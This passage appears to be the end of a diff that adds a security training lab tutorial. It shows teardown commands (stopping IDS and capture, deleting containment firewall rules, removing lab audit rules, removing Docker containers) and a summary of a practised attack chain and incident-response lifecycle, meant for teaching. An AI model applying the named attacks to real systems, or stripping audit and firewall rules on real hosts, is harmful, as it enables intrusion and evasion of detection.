+sudo pkill -f "suricata.*suricata-lab" 2>/dev/null || true
+sudo pkill tcpdump 2>/dev/null || true
+# Remove containment firewall rules
+sudo iptables -D DOCKER-USER -d 172.30.0.20 -p tcp --dport 6200 -j DROP 2>/dev/null || true
+sudo iptables -D DOCKER-USER -d 172.30.0.20 -p tcp --dport 21 -j DROP 2>/dev/null || true
+# Tear down the lab network and containers
+cd ~/irlab && docker compose down
+# Remove audit rules added for the lab
+sudo rm -f /etc/audit/rules.d/lab.rules
+sudo augenrules --load && sudo systemctl restart auditd
+# Optional: remove pulled images to reclaim disk
+docker rmi vulnerables/web-dvwa:latest tleemcjr/metasploitable2:latest \
+  bkimminich/juice-shop:v16.0.0 gobuster:v3.6 2>/dev/null || true
+# Keep ~/irlab/evidence and recon for your records, or remove everything:
+# rm -rf ~/irlab
+echo "Cleanup complete."
+
+Summary and Key Takeaways
+• You built an isolated, reproducible vulnerable lab with Docker Compose and attacked it only within a private network - the correct, ethical way to practise offensive techniques.
+• You ran a complete attack chain: reconnaissance (nmap, nikto, gobuster), web exploitation (SQL injection with sqlmap and manual login bypass), credential attacks (Hydra against a tokenised form), and a known-service exploit (vsftpd 2.3.4 backdoor via Metasploit).
+• You then executed the full incident response lifecycle: Identification with a tuned Suricata IDS plus packet capture; host analysis with auditd, artefact inspection, and rootkit scanning; Containment with targeted iptables DROP rules proven effective; Eradication of the attacker artefact; Recovery with a verified service restart; and Lessons Learned in a written report.
+• Crucially, you preserved evidence with sha256sum before making changes - demonstrating integrity-first evidence handling that holds up in real investigations.
+• The most transferable skill is the mindset shift: every offensive action leaves detectable indicators, and a defender who understands the attack can map each indicator to a control that detects, contains, and remediates it.
+
